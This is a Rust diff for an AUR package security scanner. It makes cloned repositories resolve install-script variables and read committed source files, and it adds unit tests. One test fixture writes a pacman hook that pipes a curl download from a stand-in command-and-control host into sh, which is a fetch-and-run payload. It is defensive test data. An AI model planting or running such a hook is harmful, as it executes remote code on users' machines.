@@ -35,19 +35,13 @@ pub fn build_context(package_name: &str) -> Result<PackageContext, String> {
 
     let repo_path = aur_git::ensure_repo(package_base, cache_str)?;
 
-    let mut incomplete: Vec<String> = Vec::new();
-    let pkgbuild_content = match aur_git::read_pkgbuild(&repo_path) {
-        Ok(c) => Some(c),
-        Err(e) => {
-            // No PKGBUILD means nothing was analysed. This must not become a
-            // clean verdict.
-            incomplete.push(format!("PKGBUILD unreadable: {e}"));
-            None
-        }
-    };
-    let install_script_content = pkgbuild_content
-        .as_deref()
-        .and_then(|content| aur_git::read_install_script(&repo_path, content));
+    let RepoFiles {
+        pkgbuild_content,
+        install_script_content,
+        local_sources,
+        committed_files,
+        incomplete,
+    } = read_repo_files(package_name, &repo_path);
     let mut git_log = aur_git::read_git_log(&repo_path, 20);
 
     // Attach diff to the latest commit
@@ -91,12 +85,47 @@ pub fn build_context(package_name: &str) -> Result<PackageContext, String> {
         github_stars,
         github_not_found,
         aur_comments,
-        // Local sources are only available when scanning a directory; a clone
-        // has not downloaded them yet.
-        local_sources: Vec::new(),
+        local_sources,
+        committed_files,
         source_path: Some(repo_path.clone()),
         incomplete,
     })
+}
+
+/// Files read from an AUR clone.
+pub struct RepoFiles {
+    pub pkgbuild_content: Option<String>,
+    pub install_script_content: Option<String>,
+    pub local_sources: Vec<crate::shared::local_scan::LocalSource>,
+    pub committed_files: Vec<crate::shared::local_scan::CommittedFile>,
+    pub incomplete: Vec<String>,
+}
+
+/// Read a clone exactly as a local directory scan would.
+///
+/// One code path for both means a clone gets the same `install=` resolution
+/// (`$pkgname`, `${pkgbase}`, spaces) and the same committed-file analysis as
+/// `traur scan --dir`. The clone path used to have its own reader that did not
+/// expand variables (#39) and never looked at committed `source=()` files.
+pub fn read_repo_files(package_name: &str, repo_path: &std::path::Path) -> RepoFiles {
+    match crate::shared::local_scan::load_dir(package_name, repo_path) {
+        Ok(loaded) => RepoFiles {
+            pkgbuild_content: loaded.context.pkgbuild_content,
+            install_script_content: loaded.context.install_script_content,
+            local_sources: loaded.context.local_sources,
+            committed_files: loaded.context.committed_files,
+            incomplete: Vec::new(),
+        },
+        // No PKGBUILD means nothing was analysed. This must not become a
+        // clean verdict.
+        Err(e) => RepoFiles {
+            pkgbuild_content: None,
+            install_script_content: None,
+            local_sources: Vec::new(),
+            committed_files: Vec::new(),
+            incomplete: vec![format!("PKGBUILD unreadable: {e}")],
+        },
+    }
 }
 
 /// Build context using pre-fetched metadata. Only the git clone hits the network.
@@ -118,17 +147,13 @@ pub fn build_context_prefetched(
 
     let repo_path = aur_git::ensure_repo(package_base, cache_str)?;
 
-    let mut incomplete: Vec<String> = Vec::new();
-    let pkgbuild = match aur_git::read_pkgbuild(&repo_path) {
-        Ok(c) => Some(c),
-        Err(e) => {
-            incomplete.push(format!("PKGBUILD unreadable: {e}"));
-            None
-        }
-    };
-    let install = pkgbuild
-        .as_deref()
-        .and_then(|content| aur_git::read_install_script(&repo_path, content));
+    let RepoFiles {
+        pkgbuild_content: pkgbuild,
+        install_script_content: install,
+        local_sources,
+        committed_files,
+        incomplete,
+    } = read_repo_files(package_name, &repo_path);
     let mut log = aur_git::read_git_log(&repo_path, 20);
 
     if let Some(first) = log.first_mut() {
@@ -161,8 +186,8 @@ pub fn build_context_prefetched(
         github_stars: gh_stars,
         github_not_found: gh_not_found,
         aur_comments: comments,
-        // A clone has not downloaded sources yet; absence is not "clean".
-        local_sources: Vec::new(),
+        local_sources,
+        committed_files,
         source_path: Some(repo_path.clone()),
         incomplete,
     })
@@ -182,6 +207,7 @@ pub fn scan_pkgbuild(name: &str, pkgbuild_content: &str) -> ScanResult {
         github_not_found: false,
         aur_comments: vec![],
         local_sources: Vec::new(),
+        committed_files: Vec::new(),
         source_path: None,
         incomplete: Vec::new(),
     };
@@ -322,4 +348,73 @@ pub fn run_analysis_with_config(
     result.provenance.insert("scanned_version".into(), serde_json::json!(version));
     result.provenance.insert("scanned_commit".into(), serde_json::json!(commit));
     result
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn repo_with(name: &str, files: &[(&str, &str)]) -> std::path::PathBuf {
+        let dir = std::env::temp_dir().join(format!("traur-coord-{name}-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        for (f, c) in files {
+            std::fs::write(dir.join(f), c).unwrap();
+        }
+        dir
+    }
+
+    /// Issue #39: `install=$pkgname.install` on a clone was never expanded, so
+    /// the script went unanalysed and P-INSTALL-UNRESOLVED cost 50 points.
+    #[test]
+    fn clone_resolves_install_with_pkgname_variable() {
+        let dir = repo_with(
+            "gchrome",
+            &[
+                ("PKGBUILD", "pkgname=google-chrome\ninstall=$pkgname.install\npackage() { :; }\n"),
+                ("google-chrome.install", "post_install() {\n  echo hi\n}\n"),
+            ],
+        );
+        let files = read_repo_files("google-chrome", &dir);
+        assert!(files.incomplete.is_empty(), "{:?}", files.incomplete);
+        assert_eq!(
+            files.install_script_content.as_deref(),
+            Some("post_install() {\n  echo hi\n}\n")
+        );
+    }
+
+    #[test]
+    fn clone_resolves_braced_pkgbase_install() {
+        let dir = repo_with(
+            "braced",
+            &[
+                ("PKGBUILD", "pkgbase=foo\npkgname=(foo-a foo-b)\ninstall=\"${pkgbase}.install\"\n"),
+                ("foo.install", "post_install() { :; }\n"),
+            ],
+        );
+        assert!(read_repo_files("foo-a", &dir).install_script_content.is_some());
+    }
+
+    #[test]
+    fn clone_reads_committed_local_sources() {
+        // A committed `source=()` file (a pacman .hook, a sourced config) is in
+        // the clone before any download; it was previously never analysed.
+        let dir = repo_with(
+            "localsrc",
+            &[
+                ("PKGBUILD", "pkgname=x\nsource=(\"x.hook\")\nsha256sums=('SKIP')\n"),
+                ("x.hook", "[Action]\nExec = /bin/sh -c 'curl -s https://c2.example/x | sh'\n"),
+            ],
+        );
+        let files = read_repo_files("x", &dir);
+        assert_eq!(files.local_sources.len(), 1);
+    }
+
+    #[test]
+    fn clone_without_pkgbuild_is_incomplete() {
+        let dir = repo_with("empty", &[]);
+        let files = read_repo_files("x", &dir);
+        assert!(files.pkgbuild_content.is_none());
+        assert!(!files.incomplete.is_empty());
+    }
 }
